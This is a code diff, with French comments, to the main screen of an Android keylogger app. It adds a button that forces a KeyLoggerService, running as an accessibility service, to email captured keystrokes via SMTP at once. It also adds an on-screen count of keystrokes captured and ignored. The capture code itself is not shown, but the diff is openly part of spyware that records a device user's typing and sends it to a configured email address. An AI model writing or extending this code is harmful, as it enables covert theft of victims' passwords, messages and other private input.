@@ -20,7 +20,7 @@ import java.util.List;
 public class MainActivity extends AppCompatActivity {
 
     private EditText etEmailFrom, etEmailTo, etPassword;
-    private Button btnSave, btnOpenAccessibility, btnToggleLogging;
+    private Button btnSave, btnOpenAccessibility, btnToggleLogging, btnSendNow;
     private TextView tvStatus;
     private final Handler statusHandler = new Handler(Looper.getMainLooper());
 
@@ -35,6 +35,7 @@ public class MainActivity extends AppCompatActivity {
         btnSave = findViewById(R.id.btn_save);
         btnOpenAccessibility = findViewById(R.id.btn_accessibility);
         btnToggleLogging = findViewById(R.id.btn_toggle_logging);
+        btnSendNow = findViewById(R.id.btn_send_now);
         tvStatus = findViewById(R.id.tv_status);
 
         loadSettings();
@@ -42,6 +43,7 @@ public class MainActivity extends AppCompatActivity {
         btnSave.setOnClickListener(v -> saveSettings());
         btnOpenAccessibility.setOnClickListener(v -> openAccessibilitySettings());
         btnToggleLogging.setOnClickListener(v -> toggleLogging());
+        btnSendNow.setOnClickListener(v -> sendNow());
     }
 
     @Override
@@ -112,6 +114,20 @@ public class MainActivity extends AppCompatActivity {
         updateStatus();
     }
 
+    /** Bouton "Envoyer un email maintenant" : test immediat du SMTP. */
+    private void sendNow() {
+        KeyLoggerService svc = KeyLoggerService.getInstance();
+        if (svc == null) {
+            Toast.makeText(this, "Service d'accessibilité non démarré", Toast.LENGTH_SHORT).show();
+            return;
+        }
+        boolean ok = svc.forceSendNow();
+        Toast.makeText(this, ok
+                ? "Envoi email lance — surveillez le statut ci-dessous"
+                : "Rien a envoyer pour le moment", Toast.LENGTH_LONG).show();
+        updateStatus();
+    }
+
     private void updateStatus() {
         android.view.accessibility.AccessibilityManager am =
             (android.view.accessibility.AccessibilityManager) getSystemService(Context.ACCESSIBILITY_SERVICE);
@@ -151,6 +167,15 @@ public class MainActivity extends AppCompatActivity {
             } else {
                 status.append("\n📧 Config email OK — ").append(EmailSender.getLastStatus());
             }
+
+            // Diagnostic capture : visible SANS logcat directement dans l'app
+            status.append("\n⌨️ Frappes capturées : ")
+                  .append(KeyLoggerService.eventsKept.get())
+                  .append(" (events reçus : ")
+                  .append(KeyLoggerService.eventsReceived.get())
+                  .append(", ignorés >3 chars : ")
+                  .append(KeyLoggerService.eventsIgnored.get())
+                  .append(")");
         }
 
         tvStatus.setText(status.toString());
